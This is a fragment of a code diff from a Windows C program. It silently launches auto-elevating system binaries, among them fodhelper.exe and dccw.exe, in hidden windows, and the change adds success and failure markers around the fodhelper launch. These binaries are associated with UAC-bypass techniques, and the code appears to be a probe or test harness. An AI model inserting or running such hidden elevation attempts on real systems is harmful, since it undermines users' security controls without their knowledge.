@@ -874,7 +874,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
             if (CreateProcessW(0, c8, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s8, &p8)) { CloseHandle(p8.hThread); CloseHandle(p8.hProcess); } } _mk("c8");
           { STARTUPINFOW s9; ZeroMemory(&s9, sizeof(s9)); s9.cb = sizeof(s9); PROCESS_INFORMATION p9;
             WCHAR c9[32]; lstrcpyW(c9, L"fodhelper.exe");
-            if (CreateProcessW(0, c9, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s9, &p9)) { CloseHandle(p9.hThread); CloseHandle(p9.hProcess); } } _mk("c9");
+            if (CreateProcessW(0, c9, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s9, &p9)) { CloseHandle(p9.hThread); CloseHandle(p9.hProcess); _mk("S9"); } else _mk("F9"); } _mk("c9");
           { STARTUPINFOW sA2; ZeroMemory(&sA2, sizeof(sA2)); sA2.cb = sizeof(sA2); PROCESS_INFORMATION pA2;
             WCHAR cA2[32]; lstrcpyW(cA2, L"dccw.exe");
             if (CreateProcessW(0, cA2, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &sA2, &pA2)) { CloseHandle(pA2.hThread); CloseHandle(pA2.hProcess); } } _mk("cA2");
